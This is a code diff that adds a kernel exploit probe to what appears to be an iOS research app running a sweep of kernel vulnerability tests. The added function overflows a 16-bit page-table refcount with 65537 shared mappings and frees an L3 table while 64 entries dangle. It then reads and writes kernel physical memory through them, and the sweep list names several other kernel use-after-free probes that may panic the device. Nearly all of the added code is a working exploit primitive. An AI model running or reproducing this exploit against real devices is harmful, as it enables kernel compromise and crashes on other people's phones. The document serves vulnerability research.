@@ -6067,6 +6067,127 @@ static void mediaremoted_probe(void)
     sum_line("mrd: no marker file (resp=%d) - likely patched/blocked", gotResp);
 }
 
+// ===== pmap pt_desc refcount overflow -> dangling L3 PTE (physical UAF) =====
+// Port of Indegosblade/pmap-tte-remove poc_v13_rw_proof.c (Kevin Estrada).
+// uint16 pt_desc refcount wraps at 65537 MAP_SHARED maps of one page; one
+// unmap frees the L3 table while 64 PTEs dangle -> kernel R/W into freed phys.
+// Confirmed A13/A17/A19; A12 untested - this probe self-diagnoses.
+// Pure Mach traps, no entitlements. Unmapping dangling PTEs at the end may
+// panic (pmap_tte_remove inconsistent-state assertion) = bug confirmed.
+extern kern_return_t mach_vm_allocate(vm_map_t, uint64_t *, uint64_t, int);
+extern kern_return_t mach_vm_deallocate(vm_map_t, uint64_t, uint64_t);
+extern kern_return_t mach_vm_map(vm_map_t, uint64_t *, uint64_t,
+    uint64_t, int, mach_port_t, uint64_t,
+    boolean_t, vm_prot_t, vm_prot_t, vm_inherit_t);
+extern kern_return_t mach_make_memory_entry_64(vm_map_t, uint64_t *,
+    uint64_t, vm_prot_t, mach_port_t *, mach_port_t);
+
+#define PMAP_OVERFLOW  65537
+#define PMAP_KEEP      64
+#define PMAP_PAGE      16384
+#define PMAP_SENTINEL  0x41
+
+static void pmap_refcount_probe(void)
+{
+    printf("[pmap] pt_desc uint16 refcount overflow probe (pmap-tte-remove)\n");
+    sum_line("pmap: refcount-overflow PUAF probe start");
+
+    uint64_t backing = 0;
+    if (mach_vm_allocate(mach_task_self(), &backing, PMAP_PAGE,
+                         VM_FLAGS_ANYWHERE) != KERN_SUCCESS) {
+        printf("[pmap] mach_vm_allocate failed\n");
+        return;
+    }
+    memset((void *)backing, PMAP_SENTINEL, PMAP_PAGE);
+
+    uint64_t esz = PMAP_PAGE;
+    mach_port_t entry = MACH_PORT_NULL;
+    kern_return_t kr = mach_make_memory_entry_64(mach_task_self(), &esz,
+        (uint64_t)backing, VM_PROT_READ | VM_PROT_WRITE, &entry,
+        MACH_PORT_NULL);
+    if (kr != KERN_SUCCESS) {
+        printf("[pmap] make_memory_entry kr=%d\n", kr);
+        mach_vm_deallocate(mach_task_self(), backing, PMAP_PAGE);
+        return;
+    }
+    printf("[pmap] backing=0x%llx entry=0x%x\n",
+           (unsigned long long)backing, entry);
+
+    uint64_t *maps = calloc(PMAP_OVERFLOW, sizeof(*maps));
+    if (!maps) { printf("[pmap] calloc failed\n"); return; }
+
+    int created = 0;
+    uint64_t t0 = mach_absolute_time();
+    for (int i = 0; i < PMAP_OVERFLOW; i++) {
+        uint64_t a = 0;
+        kr = mach_vm_map(mach_task_self(), &a, PMAP_PAGE, 0,
+                         VM_FLAGS_ANYWHERE, entry, 0, FALSE,
+                         VM_PROT_READ | VM_PROT_WRITE,
+                         VM_PROT_READ | VM_PROT_WRITE, VM_INHERIT_NONE);
+        if (kr != KERN_SUCCESS) {
+            printf("[pmap] map failed i=%d kr=%d created=%d\n", i, kr, created);
+            break;
+        }
+        maps[created++] = a;
+        if (created % 8192 == 0) {
+            printf("[pmap] mapped %d/%d\n", created, PMAP_OVERFLOW);
+            sum_line("pmap: mapped %d", created);
+        }
+    }
+    printf("[pmap] OVERFLOW phase done created=%d (refcount=%d mod 65536)\n",
+           created, created % 65536);
+    if (created < PMAP_OVERFLOW) {
+        // partial overflow still wraps if >= 65537; below that no wrap
+        sum_line("pmap: only %d maps - refcount wrap needs %d", created, PMAP_OVERFLOW);
+    }
+
+    int to_free = created - PMAP_KEEP;
+    if (to_free > 0) {
+        for (int i = created - 1; i >= PMAP_KEEP; i--)
+            mach_vm_deallocate(mach_task_self(), maps[i], PMAP_PAGE);
+        printf("[pmap] freed %d, keeping %d dangling PTEs\n", to_free, PMAP_KEEP);
+        sum_line("pmap: L3 table freed, %d dangling PTEs", PMAP_KEEP);
+    }
+
+    // kernel read+write proof through dangling PTEs
+    int kreads = 0, confirmed = 0;
+    for (int i = 0; i < PMAP_KEEP && i < created; i++) {
+        volatile uint64_t *p64 = (volatile uint64_t *)maps[i];
+        volatile unsigned char *p8 = (volatile unsigned char *)maps[i];
+        uint64_t v = *p64;
+        int looks_pte = ((v & 3) == 3) && ((v >> 12) != 0);
+        int not_sentinel = (v != 0x4141414141414141ULL) && (v != 0);
+        if (looks_pte || not_sentinel) kreads++;
+        *p8 = 0xBB;
+        if (*p8 == 0xBB) confirmed++;
+        if (i < 8 || looks_pte)
+            printf("[pmap] [%d] pte=0x%016llx %s w=%s\n", i,
+                   (unsigned long long)v,
+                   looks_pte ? "KERNEL-PTE" : (not_sentinel ? "KDATA" : "zero"),
+                   (*p8 == 0xBB) ? "ok" : "stale");
+    }
+    printf("[pmap] RESULT kreads=%d/%d writes=%d/%d\n",
+           kreads, PMAP_KEEP, confirmed, PMAP_KEEP);
+    if (kreads > 0 && confirmed > 0)
+        sum_line("pmap: KERNEL R/W via dangling PTE CONFIRMED kreads=%d writes=%d",
+                 kreads, confirmed);
+    else if (confirmed > 0)
+        sum_line("pmap: write-through %d/%d (reads raced zeroing)", confirmed, PMAP_KEEP);
+    else
+        sum_line("pmap: no write-through - A12 refcount likely differs/patched");
+
+    // unmap dangling PTEs: on vulnerable kernels this fires pmap_tte_remove
+    // inconsistent-state panic = bug confirmed even without RW proof
+    printf("[pmap] unmapping dangling PTEs (panic = bug confirmed)\n");
+    for (int i = 0; i < PMAP_KEEP && i < created; i++)
+        mach_vm_deallocate(mach_task_self(), maps[i], PMAP_PAGE);
+    mach_port_deallocate(mach_task_self(), entry);
+    mach_vm_deallocate(mach_task_self(), backing, PMAP_PAGE);
+    free(maps);
+    printf("[pmap] done (no panic - kernel handled it)\n");
+    (void)t0;
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -6214,6 +6335,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(ipctab_probe);      // ipc port-request table OOB race (27.2 fix wave) - may panic
         SWEEP_PHASE(igmp_uaf_probe);    // 86916 multicast ip_msource UAF (live on ALL 18.x) - may panic
         SWEEP_PHASE(ipcfree_probe);     // 112517/112516/112514 ipc freelist churn (27.2 wave) - may panic
+        SWEEP_PHASE(pmap_refcount_probe); // pt_desc uint16 overflow -> dangling L3 PTE kernel R/W (A13-A19 confirmed, A12?) - may panic
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ave2_64747_probe);  // 64747 macOS->iOS wire-format create/configure probe
